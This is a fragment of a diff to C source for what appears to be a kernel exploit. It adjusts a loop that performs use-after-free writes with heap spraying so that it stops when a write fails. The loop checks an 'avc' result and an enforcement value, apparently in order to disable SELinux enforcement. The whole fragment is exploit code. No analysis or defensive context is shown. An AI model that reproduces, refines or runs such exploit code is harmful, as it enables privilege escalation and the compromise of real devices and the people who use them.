@@ -3007,11 +3007,14 @@ int main(int argc, char **argv) {
                     if (enf == 0) avc_ok = 1;
                 }
             } else if (cur_mode == 2) {
-                for (int ci = rep_n - 1; ci >= 0 && !avc_ok; ci--) {
+                int wfail = 0;
+                for (int ci = rep_n - 1; ci >= 0 && !avc_ok && !wfail;
+                     ci--) {
                     for (int t = 0; t < 2 && !avc_ok; t++) {
                         if (direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                              spread_ms) < 0) {
                             fprintf(stderr, "[-] avc: UAF write failed\n");
+                            wfail = 1;
                             break;
                         }
                         spray_drain();
@@ -3029,6 +3032,8 @@ int main(int argc, char **argv) {
                         if (enf == 0) avc_ok = 1;
                     }
                 }
+                if (wfail)
+                    break;
             } else {
                 if (direct_uaf_write(rb.cand[0] + 28, spray_n,
                                      spread_ms) < 0) {
